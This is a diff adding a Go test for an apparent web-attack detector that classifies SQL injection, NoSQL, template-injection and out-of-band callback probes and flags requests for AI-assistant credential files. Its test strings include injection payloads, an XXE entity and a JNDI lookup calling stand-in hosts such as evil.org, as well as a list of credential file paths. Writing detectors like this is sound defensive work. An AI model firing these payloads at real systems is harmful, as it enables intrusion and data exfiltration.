@@ -1064,3 +1064,128 @@ func TestRound3OffPathGraphQLMultipartAndJWTX5CZeroAlloc(t *testing.T) {
 		t.Fatalf("Round 3 off-path GraphQL / multipart InspectAgentic allocated %.1f allocs/op, want 0", allocs)
 	}
 }
+
+func TestV160ProbeClassOOBCallbackAndAIBaitPaths(t *testing.T) {
+	// 1. O'Reilly contraction & 2026-12 date slug exemptions -> ProbeBaseline (0 false positives!).
+	shUsers := CanonicalizeRoute("/api/v1/users", "application/json")
+	for _, q := range []string{
+		"last_name=O%27Reilly&month=2026-12",
+		"author=d'Arcy&note=don't+panic&range=10-20",
+	} {
+		obs := ClassifyRequestProbe(http.MethodGet, shUsers.RouteHash, "/api/v1/users", q, "", 0, false)
+		if obs.Class != ProbeBaseline {
+			t.Fatalf("false positive on benign query %q: got class=%s (%+v)", q, obs.Class, obs)
+		}
+	}
+
+	// 2. Order-independent ShapeKey32 + CyberStrike repeatBaseline twin `^m[0-9a-f]{10}$` nonces!
+	obsAB := ClassifyRequestProbe(http.MethodGet, shUsers.RouteHash, "/api/v1/users", "a=1001&b=active&cb=m0123456789", "", 0, false)
+	obsBA := ClassifyRequestProbe(http.MethodGet, shUsers.RouteHash, "/api/v1/users", "b=active&a=1002-1&cb=mabcdef0123", "", 1001, true)
+	if !obsAB.HasTwinNonceM10 || !obsAB.HasBaselineInt || obsAB.BaselineInt != 1001 {
+		t.Fatalf("expected twin nonce + baseline int 1001, got %+v", obsAB)
+	}
+	if obsAB.ShapeKey32 != obsBA.ShapeKey32 {
+		t.Fatalf("ShapeKey32 not order/nonce-independent: %x != %x", obsAB.ShapeKey32, obsBA.ShapeKey32)
+	}
+	if obsBA.Class != ProbeArithEval || !obsBA.HasArithEval || obsBA.ArithResult != 1001 {
+		t.Fatalf("expected 1002-1 == 1001 -> ProbeArithEval (1001), got %+v", obsBA)
+	}
+
+	// 3. Vortex 5-digit mintTemplateCanary() int64 multiplication ({{48271*73919}} = 3568144049, > int32 max!).
+	obsVortex := ClassifyRequestProbe(http.MethodPost, shUsers.RouteHash, "/api/v1/users", "", `{"name":"{{48271*73919}}"}`, 0, false)
+	if obsVortex.Class != ProbeArithEval || !obsVortex.HasArithEval || obsVortex.ArithResult != 48271*73919 {
+		t.Fatalf("expected Vortex 5-digit int64 canary evaluation %d, got %+v", int64(48271)*73919, obsVortex)
+	}
+
+	// 4. Quote syntax, BoolTrue, BoolFalse, TypeCoercion, TimeDelay.
+	if got := ClassifyRequestProbe(http.MethodGet, shUsers.RouteHash, "/api/v1/users", "id=1001'", "", 0, false).Class; got != ProbeQuoteSyntax {
+		t.Fatalf("expected ProbeQuoteSyntax, got %s", got)
+	}
+	if got := ClassifyRequestProbe(http.MethodGet, shUsers.RouteHash, "/api/v1/users", "id=1+OR+1=1", "", 0, false).Class; got != ProbeBoolTrue {
+		t.Fatalf("expected ProbeBoolTrue, got %s", got)
+	}
+	if got := ClassifyRequestProbe(http.MethodGet, shUsers.RouteHash, "/api/v1/users", "id=1+AND+1=2", "", 0, false).Class; got != ProbeBoolFalse {
+		t.Fatalf("expected ProbeBoolFalse, got %s", got)
+	}
+	if got := ClassifyRequestProbe(http.MethodPost, shUsers.RouteHash, "/api/v1/users", "", `{"role":{"$ne":"guest"}}`, 0, false).Class; got != ProbeTypeCoercion {
+		t.Fatalf("expected ProbeTypeCoercion, got %s", got)
+	}
+	if got := ClassifyRequestProbe(http.MethodGet, shUsers.RouteHash, "/api/v1/users", "id=1;SELECT+pg_sleep(5)", "", 0, false).Class; got != ProbeTimeDelay {
+		t.Fatalf("expected ProbeTimeDelay, got %s", got)
+	}
+
+	// 5. Standardized passive zero-dial `oob_callback_probe`:
+	//    (a) 75 pts hard on .oob.cyberstrike.io, <24hex>+:8053, XML SYSTEM + hex entities, and ${jndi:
+	hardOOBCases := []struct {
+		q    string
+		body string
+	}{
+		{"url=http://a1b2c3.oob.cyberstrike.io/p", ""},
+		{"cb=http://0123456789abcdef01234567.attacker-oob.net:8053/hit", ""},
+		{"", `<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://a1b2c3d4e5f60718293a4b5c.evil.org/x">]><r>&xxe;</r>`},
+		{"", `{"msg":"${jndi:ldap://deadbeef0123456789abcdef.evil.org/a}"}`},
+		{"url=&#x68;&#x74;&#x74;&#x70;://xx.bxss.me/t", ""},
+	}
+	for i, tc := range hardOOBCases {
+		r := &http.Request{
+			Method: http.MethodPost,
+			Host:   "api.acme.example",
+			URL:    &url.URL{Path: "/api/v1/import", RawQuery: tc.q},
+			Header: http.Header{"Content-Type": {"application/json"}},
+		}
+		res := InspectAgentic(r, "/api/v1/import", tc.body, AgenticOptions{})
+		if res.Count == 0 || res.Findings[0].Name != "oob_callback_probe" || res.Findings[0].Points != 75 || res.OASTDomain == "" {
+			t.Fatalf("hard OOB case #%d failed: got %+v", i, res)
+		}
+	}
+
+	//    (b) 35 pts soft (Once=true) on <24-lowercase-hex>.<ext-domain> inside URL/SSRF sink param
+	rSoft := &http.Request{
+		Method: http.MethodPost,
+		Host:   "api.acme.example",
+		URL:    &url.URL{Path: "/api/v1/preview"},
+		Header: http.Header{"Content-Type": {"application/json"}},
+	}
+	resSoft := InspectAgentic(rSoft, "/api/v1/preview", `{"callback_url":"https://ssrf.0123456789abcdef01234567.custom-c2.org/hook"}`, AgenticOptions{})
+	if resSoft.Count == 0 || resSoft.Findings[0].Name != "oob_callback_probe" || resSoft.Findings[0].Points != 35 || !resSoft.Findings[0].Once {
+		t.Fatalf("expected 35-pt Once oob_callback_probe on <24hex> URL sink, got %+v", resSoft)
+	}
+
+	//    (c) 0 pts on internal .oob.corp CMDB JSON & non-sink fields (F2-D zero-FPR!)
+	for _, benignCMDB := range []string{
+		`{"hostname":"switch01.oob.corp","mgmt_ip":"10.20.30.40"}`,
+		`{"url":"https://0123456789abcdef01234567.oob.corp/redfish/v1"}`,
+		`{"trace_note":"0123456789abcdef01234567.telemetry.org"}`,
+	} {
+		if res := InspectAgentic(rSoft, "/api/v1/cmdb", benignCMDB, AgenticOptions{}); res.Count != 0 {
+			t.Fatalf("false positive on benign CMDB JSON %s: %+v", benignCMDB, res)
+		}
+	}
+
+	// 6. AI-assistant credential bait paths (/.claude/.credentials.json, /.claude/settings.json, /.mcp.json, /.cursor/mcp.json, /.vscode/mcp.json)
+	for _, p := range []string{
+		"/.claude/.credentials.json",
+		"/.claude/settings.json",
+		"/.mcp.json",
+		"/.cursor/mcp.json",
+		"/.vscode/mcp.json",
+	} {
+		rBait := &http.Request{
+			Method: http.MethodGet,
+			Host:   "app.acme.example",
+			URL:    &url.URL{Path: p},
+		}
+		res := InspectAgentic(rBait, p, "", AgenticOptions{})
+		if !hasFinding(res, "mcp_probe") {
+			t.Fatalf("expected mcp_probe on AI credential bait path %s, got %+v", p, res)
+		}
+	}
+
+	// 7. Zero-alloc assertion on ClassifyRequestProbe.
+	if allocs := testing.AllocsPerRun(500, func() {
+		_ = ClassifyRequestProbe(http.MethodGet, shUsers.RouteHash, "/api/v1/users", "last_name=O%27Reilly&month=2026-12", "", 0, false)
+		_ = ClassifyRequestProbe(http.MethodPost, shUsers.RouteHash, "/api/v1/users", "", `{"name":"{{48271*73919}}"}`, 0, false)
+	}); allocs != 0 {
+		t.Fatalf("ClassifyRequestProbe allocated %.2f allocs/op, want 0", allocs)
+	}
+}
